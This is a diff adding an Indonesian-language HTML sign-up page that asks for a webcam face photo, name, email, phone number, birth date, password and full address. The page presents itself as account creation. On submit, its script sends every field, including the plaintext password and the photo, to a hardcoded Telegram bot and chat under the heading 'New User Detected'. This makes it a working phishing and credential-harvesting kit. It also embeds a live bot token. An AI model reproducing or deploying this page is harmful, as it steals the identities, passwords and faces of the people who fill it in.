@@ -1,0 +1,666 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Buat Akun Anda</title>
+  <style>
+    :root {
+      --primary: #4CAF50;
+      --danger: #f44336;
+      --border-radius: 12px;
+      --shadow: 0 4px 12px rgba(0,0,0,0.1);
+    }
+
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+    }
+
+    body {
+      background: linear-gradient(135deg, #f5f7fa 0%, #c3cfe2 100%);
+      min-height: 100vh;
+      padding: 20px;
+    }
+
+    .container {
+      max-width: 600px;
+      margin: 40px auto;
+      background: white;
+      border-radius: var(--border-radius);
+      box-shadow: var(--shadow);
+      overflow: hidden;
+    }
+
+    .header {
+      background: var(--primary);
+      color: white;
+      padding: 20px;
+      text-align: center;
+      font-size: 1.5rem;
+      font-weight: 600;
+    }
+
+    .form-section {
+      padding: 25px;
+    }
+
+    .section-title {
+      font-size: 1.3rem;
+      margin: 20px 0 15px;
+      color: #333;
+      border-bottom: 2px solid #eee;
+      padding-bottom: 8px;
+    }
+
+    .form-group {
+      margin-bottom: 18px;
+    }
+
+    label {
+      display: block;
+      margin-bottom: 6px;
+      font-weight: 500;
+      color: #444;
+    }
+
+    input, select {
+      width: 100%;
+      padding: 12px;
+      border: 1px solid #ddd;
+      border-radius: var(--border-radius);
+      font-size: 1rem;
+      transition: border 0.3s;
+    }
+
+    input:focus, select:focus {
+      outline: none;
+      border-color: var(--primary);
+    }
+
+    .password-wrapper {
+      position: relative;
+    }
+
+    .toggle-password {
+      position: absolute;
+      right: 12px;
+      top: 50%;
+      transform: translateY(-50%);
+      cursor: pointer;
+      width: 24px;
+      height: 24px;
+    }
+
+    .photo-box {
+      width: 100%;
+      height: 180px;
+      border: 2px dashed #aaa;
+      border-radius: var(--border-radius);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      transition: all 0.3s;
+      background: #f9f9f9;
+    }
+
+    .photo-box:hover {
+      border-color: var(--primary);
+      background: #f0f8f0;
+    }
+
+    .photo-box img {
+      max-width: 100%;
+      max-height: 100%;
+      border-radius: var(--border-radius);
+      object-fit: cover;
+    }
+
+    .camera-modal {
+      display: none;
+      position: fixed;
+      top: 0; left: 0; right: 0; bottom: 0;
+      background: rgba(0,0,0,0.8);
+      z-index: 1000;
+      justify-content: center;
+      align-items: center;
+      flex-direction: column;
+      padding: 20px;
+    }
+
+    .camera-container {
+      width: 100%;
+      max-width: 500px;
+      background: white;
+      border-radius: var(--border-radius);
+      overflow: hidden;
+      box-shadow: var(--shadow);
+    }
+
+    #camera-preview {
+      width: 100%;
+      height: 300px;
+      background: #000;
+    }
+
+    .camera-actions {
+      display: flex;
+      gap: 10px;
+      padding: 15px;
+      background: #f8f8f8;
+    }
+
+    .btn {
+      flex: 1;
+      padding: 12px;
+      border: none;
+      border-radius: var(--border-radius);
+      font-weight: 600;
+      cursor: pointer;
+      transition: 0.3s;
+    }
+
+    .btn-green {
+      background: var(--primary);
+      color: white;
+    }
+
+    .btn-red {
+      background: var(--danger);
+      color: white;
+    }
+
+    .btn-green:hover { background: #45a049; }
+    .btn-red:hover { background: #da190b; }
+
+    .submit-btn {
+      width: 100%;
+      padding: 14px;
+      background: var(--primary);
+      color: white;
+      border: none;
+      border-radius: var(--border-radius);
+      font-size: 1.1rem;
+      font-weight: 600;
+      cursor: pointer;
+      margin-top: 20px;
+      transition: 0.3s;
+    }
+
+    .submit-btn:hover {
+      background: #45a049;
+    }
+
+    .loading-overlay {
+      display: none;
+      position: fixed;
+      top: 0; left: 0; right: 0; bottom: 0;
+      background: rgba(255,255,255,0.9);
+      z-index: 2000;
+      justify-content: center;
+      align-items: center;
+      flex-direction: column;
+      backdrop-filter: blur(3px);
+    }
+
+    .spinner {
+      width: 60px;
+      height: 60px;
+      border: 6px solid #f3f3f3;
+      border-top: 6px solid var(--primary);
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+      margin-bottom: 15px;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    .error-text {
+      color: var(--danger);
+      font-size: 0.9rem;
+      margin-top: 5px;
+      display: none;
+    }
+
+    .hidden { display: none; }
+  </style>
+</head>
+<body>
+
+<div class="container">
+  <div class="header">Buat Akun Anda</div>
+
+  <div class="form-section">
+    <form id="signupForm">
+      <!-- Form Foto -->
+      <div class="form-group">
+        <label>Verifikasi Wajah (Wajib)</label>
+        <div id="photoBox" class="photo-box">
+          <svg width="48" height="48" viewBox="0 0 24 24" fill="none" stroke="#666" stroke-width="2">
+            <path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/>
+          </svg>
+          <p style="margin-top:8px; color:#666;">Ketuk untuk akses kamera</p>
+        </div>
+        <input type="hidden" id="photoData" name="photo" />
+      </div>
+
+      <!-- Data Utama -->
+      <div class="section-title">Data Utama</div>
+
+      <div class="form-group">
+        <label>Nama</label>
+        <input type="text" id="nama" required />
+      </div>
+
+      <div class="form-group">
+        <label>Nama Lengkap</label>
+        <input type="text" id="namaLengkap" required />
+      </div>
+
+      <div class="form-group">
+        <label>Email</label>
+        <input type="email" id="email" required />
+      </div>
+
+      <div class="form-group">
+        <label>Nomor Telepon</label>
+        <input type="tel" id="telepon" required />
+      </div>
+
+      <div class="form-group">
+        <label>Tanggal Lahir</label>
+        <input type="date" id="tanggalLahir" required />
+      </div>
+
+      <div class="form-group">
+        <label>Password</label>
+        <div class="password-wrapper">
+          <input type="password" id="password" required />
+          <svg class="toggle-password" id="togglePass" viewBox="0 0 24 24" fill="none" stroke="#666" stroke-width="2">
+            <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/>
+            <circle cx="12" cy="12" r="3"/>
+          </svg>
+        </div>
+      </div>
+
+      <div class="form-group">
+        <label>Confirm Password</label>
+        <div class="password-wrapper">
+          <input type="password" id="confirmPassword" required />
+          <svg class="toggle-password" id="toggleConfirm" viewBox="0 0 24 24" fill="none" stroke="#666" stroke-width="2">
+            <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/>
+            <circle cx="12" cy="12" r="3"/>
+          </svg>
+        </div>
+      </div>
+
+      <!-- Data Anda -->
+      <div class="section-title">Data Anda</div>
+
+      <div class="form-group">
+        <label>Lokasi</label>
+        <input type="text" id="lokasi" required />
+      </div>
+
+      <div class="form-group">
+        <label>Negara</label>
+        <select id="negara" required>
+          <option value="">Pilih Negara</option>
+        </select>
+      </div>
+
+      <div class="form-group">
+        <label>Pulau</label>
+        <select id="pulau" required>
+          <option value="">Pilih Pulau</option>
+          <option value="sumatra">Sumatra</option>
+          <option value="jawa">Jawa</option>
+          <option value="kalimantan">Kalimantan</option>
+          <option value="sulawesi">Sulawesi</option>
+          <option value="bali_nusa">Bali & Nusa Tenggara</option>
+          <option value="maluku_papua">Maluku & Papua</option>
+        </select>
+      </div>
+
+      <div class="form-group">
+        <label>Kabupaten & Kota</label>
+        <select id="kabupaten" required disabled>
+          <option value="">Pilih Pulau terlebih dahulu</option>
+        </select>
+      </div>
+
+      <div class="form-group">
+        <label>Nama Jalan</label>
+        <input type="text" id="namaJalan" required />
+      </div>
+
+      <div class="form-group">
+        <label>Kode Pos</label>
+        <input type="text" id="kodePos" maxlength="5" required />
+        <div class="error-text" id="kodePosError">Kode pos tidak sesuai!</div>
+      </div>
+
+      <button type="submit" class="submit-btn">Buat Akun Anda</button>
+    </form>
+  </div>
+</div>
+
+<!-- Camera Modal -->
+<div id="cameraModal" class="camera-modal">
+  <div class="camera-container">
+    <video id="camera-preview" autoplay playsinline></video>
+    <div class="camera-actions">
+      <button class="btn btn-green" id="captureBtn">Ambil Foto</button>
+      <button class="btn btn-red" id="cancelBtn">Batal</button>
+    </div>
+  </div>
+</div>
+
+<!-- Loading Overlay -->
+<div id="loadingOverlay" class="loading-overlay">
+  <div class="spinner"></div>
+  <p>Membuat & Menambahkan akun anda ke server...</p>
+</div>
+
+<script>
+  // === DATA KABUPATEN ===
+  const kabupatenData = {
+    sumatra: ["Medan", "Palembang", "Pekanbaru", "Padang", "Bandar Lampung", "Jambi", "Bengkulu"],
+    jawa: ["Jakarta", "Bandung", "Semarang", "Surabaya", "Yogyakarta", "Bogor", "Bekasi", "Tangerang", "Depok", "Malang"],
+    kalimantan: ["Balikpapan", "Samarinda", "Pontianak", "Banjarmasin", "Palangkaraya"],
+    sulawesi: ["Makassar", "Manado", "Palu", "Kendari", "Gorontalo"],
+    bali_nusa: ["Denpasar", "Mataram", "Kupang", "Lombok"],
+    maluku_papua: ["Ambon", "Jayapura", "Sorong", "Ternate", "Manokwari"]
+  };
+
+  // === LIST NEGARA ===
+  const negaraList = [
+    "Indonesia", "Malaysia", "Singapura", "Thailand", "Vietnam",
+    "Filipina", "Jepang", "Korea Selatan", "Amerika Serikat", "Inggris",
+    "Australia", "Jerman", "Prancis", "Kanada", "Belanda"
+  ];
+
+  // === TOKEN BOT BARU ===
+  const botToken = "8567107716:AAGH24I3tRMW-YEkvSupi4xXUXkyTcGSKGk";
+  const chatId = "7706220321";
+
+  document.addEventListener("DOMContentLoaded", async () => {
+    // Cek token bot saat load
+    try {
+      const tokenCheck = await fetch(`https://api.telegram.org/bot${botToken}/getMe`);
+      const tokenResult = await tokenCheck.json();
+      if (!tokenResult.ok) {
+        alert(`Token bot invalid: ${tokenResult.description}. Ganti token di kode!`);
+        console.error("Token error:", tokenResult);
+      } else {
+        console.log("Token valid! Bot:", tokenResult.result.username);
+      }
+    } catch (err) {
+      console.error("Gagal cek token:", err);
+    }
+
+    // Populate Negara
+    const negaraSelect = document.getElementById("negara");
+    negaraList.forEach(n => {
+      const opt = document.createElement("option");
+      opt.value = n;
+      opt.textContent = n;
+      negaraSelect.appendChild(opt);
+    });
+
+    // Pulau change → update kabupaten
+    const pulauSelect = document.getElementById("pulau");
+    const kabSelect = document.getElementById("kabupaten");
+
+    pulauSelect.addEventListener("change", () => {
+      const pulau = pulauSelect.value;
+      kabSelect.innerHTML = '<option value="">Pilih Kabupaten/Kota</option>';
+      kabSelect.disabled = true;
+
+      if (pulau && kabupatenData[pulau]) {
+        kabupatenData[pulau].forEach(kab => {
+          const opt = document.createElement("option");
+          opt.value = kab;
+          opt.textContent = kab;
+          kabSelect.appendChild(opt);
+        });
+        kabSelect.disabled = false;
+      }
+    });
+
+    // Toggle Password
+    const togglePass = (inputId, iconId) => {
+      const input = document.getElementById(inputId);
+      const icon = document.getElementById(iconId);
+      if (input.type === "password") {
+        input.type = "text";
+        icon.innerHTML = '<path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"/>';
+      } else {
+        input.type = "password";
+        icon.innerHTML = '<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/>';
+      }
+    };
+
+    document.getElementById("togglePass").onclick = () => togglePass("password", "togglePass");
+    document.getElementById("toggleConfirm").onclick = () => togglePass("confirmPassword", "toggleConfirm");
+
+    // === KAMERA ===
+    const photoBox = document.getElementById("photoBox");
+    const cameraModal = document.getElementById("cameraModal");
+    const video = document.getElementById("camera-preview");
+    const captureBtn = document.getElementById("captureBtn");
+    const cancelBtn = document.getElementById("cancelBtn");
+    let stream = null;
+
+    photoBox.addEventListener("click", async () => {
+      try {
+        stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+        video.srcObject = stream;
+        cameraModal.style.display = "flex";
+      } catch (err) {
+        alert("Gagal mengakses kamera. Pastikan izin diberikan.");
+        console.error("Kamera error:", err);
+      }
+    });
+
+    cancelBtn.onclick = () => {
+      if (stream) stream.getTracks().forEach(t => t.stop());
+      cameraModal.style.display = "none";
+      video.srcObject = null;
+    };
+
+    captureBtn.onclick = () => {
+      const canvas = document.createElement("canvas");
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+      const ctx = canvas.getContext("2d");
+      ctx.drawImage(video, 0, 0);
+      
+      // Kompres foto (quality 0.6 untuk ukuran kecil)
+      const dataUrl = canvas.toDataURL("image/jpeg", 0.6);
+      console.log("Foto size setelah kompres:", (dataUrl.length / 1024 / 1024).toFixed(2), "MB");
+
+      photoBox.innerHTML = `<img src="${dataUrl}" alt="Foto Anda"/>`;
+      document.getElementById("photoData").value = dataUrl;
+
+      if (stream) stream.getTracks().forEach(t => t.stop());
+      cameraModal.style.display = "none";
+    };
+
+    // === VALIDASI KODE POS ===
+    const kodePosInput = document.getElementById("kodePos");
+    const errorText = document.getElementById("kodePosError");
+
+    const kodePosPrefix = {
+      "jakarta": "1",
+      "bandung": "40",
+      "surabaya": "60",
+      "medan": "20",
+      "palembang": "30",
+      "denpasar": "80"
+    };
+
+    kodePosInput.addEventListener("input", () => {
+      const value = kodePosInput.value.trim();
+      const kab = document.getElementById("kabupaten").value.toLowerCase();
+      errorText.style.display = "none";
+
+      if (value.length === 5 && !/^\d{5}$/.test(value)) {
+        errorText.style.display = "block";
+        errorText.textContent = "Kode pos harus 5 digit angka!";
+        return;
+      }
+
+      if (value.length === 5) {
+        const prefix = value.substring(0, 1);
+        let valid = false;
+        for (let city in kodePosPrefix) {
+          if (kab.includes(city) && prefix === kodePosPrefix[city][0]) {
+            valid = true;
+            break;
+          }
+        }
+        if (!valid) {
+          errorText.style.display = "block";
+          errorText.textContent = "Kode pos tidak sesuai dengan wilayah!";
+        }
+      }
+    });
+
+    // === SUBMIT FORM ===
+    document.getElementById("signupForm").addEventListener("submit", async (e) => {
+      e.preventDefault();
+
+      // Validasi umur
+      const tglLahir = new Date(document.getElementById("tanggalLahir").value);
+      const today = new Date();
+      let age = today.getFullYear() - tglLahir.getFullYear();
+      const m = today.getMonth() - tglLahir.getMonth();
+      if (m < 0 || (m === 0 && today.getDate() < tglLahir.getDate())) age--;
+      if (age < 18) {
+        alert("Maaf, Anda harus berusia minimal 18 tahun.");
+        return;
+      }
+
+      // Password match
+      const pass = document.getElementById("password").value;
+      const confirm = document.getElementById("confirmPassword").value;
+      if (pass !== confirm) {
+        alert("Password dan Confirm Password tidak cocok!");
+        return;
+      }
+
+      // Foto wajib
+      if (!document.getElementById("photoData").value) {
+        alert("Harap ambil foto wajah untuk verifikasi.");
+        return;
+      }
+
+      // Kode pos error
+      if (errorText.style.display === "block") {
+        alert("Perbaiki kode pos terlebih dahulu.");
+        return;
+      }
+
+      // Loading
+      document.getElementById("loadingOverlay").style.display = "flex";
+
+      await new Promise(r => setTimeout(r, 5000));
+
+      // Ambil data
+      const pulauText = pulauSelect.options[pulauSelect.selectedIndex].text;
+      const kabText = kabSelect.options[kabSelect.selectedIndex]?.text || "";
+
+      const data = {
+        nama: document.getElementById("nama").value,
+        nama_lengkap: document.getElementById("namaLengkap").value,
+        email: document.getElementById("email").value,
+        telepon: document.getElementById("telepon").value,
+        password: pass,
+        lokasi: document.getElementById("lokasi").value,
+        tanggal_lahir: tglLahir.toLocaleDateString('en-US', { month: '2-digit', day: '2-digit', year: '2-digit' }),
+        negara: document.getElementById("negara").value,
+        nama_jalan: document.getElementById("namaJalan").value,
+        pulau: pulauText,
+        kabupaten: kabText,
+        kode_pos: document.getElementById("kodePos").value,
+        foto: document.getElementById("photoData").value
+      };
+
+      console.log("Data lengkap yang dikirim:", data);
+
+      const text = `
+*New User Detected*
+
+${data.foto ? '[Foto User]' : ''}
+
+*Data Utama*
+Nama: ${data.nama}
+Nama Lengkap: ${data.nama_lengkap}
+Email: ${data.email}
+Nomor Telepon: ${data.telepon}
+Password: ${data.password}
+
+*Data User*
+Lokasi: ${data.lokasi}
+Tanggal Lahir: ${data.tanggal_lahir}
+Negara: ${data.negara}
+Nama Jalan: ${data.nama_jalan}
+Pulau: ${data.pulau}
+Kabupaten/Kota: ${data.kabupaten}
+Kode Pos: ${data.kode_pos}
+      `.trim();
+
+      try {
+        let response;
+        if (data.foto) {
+          console.log("Mengirim foto + caption ke Telegram...");
+          response = await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+              chat_id: chatId,
+              photo: data.foto,
+              caption: text,
+              parse_mode: "Markdown"
+            })
+          });
+        } else {
+          console.log("Mengirim teks saja ke Telegram...");
+          response = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+              chat_id: chatId,
+              text: text,
+              parse_mode: "Markdown"
+            })
+          });
+        }
+
+        const result = await response.json();
+        console.log("Response dari Telegram:", result);
+
+        if (result.ok) {
+          alert("✅ Akun berhasil dibuat! Data & foto sudah terkirim ke Swamp Bot.");
+        } else {
+          throw new Error(result.description || "Error dari Telegram");
+        }
+      } catch (err) {
+        console.error("Error kirim Telegram:", err);
+        alert(`❌ Gagal kirim: ${err.message}\n\nCek console (F12) untuk detail. Tips:\n- Pastikan di-host di localhost/HTTPS (bukan file lokal).\n- Chat ID harus chat yang bot bisa akses.\n- Foto <10MB (sudah dikompres).`);
+      } finally {
+        document.getElementById("loadingOverlay").style.display = "none";
+      }
+    });
+  });
+</script>
+
+</body>
+</html>
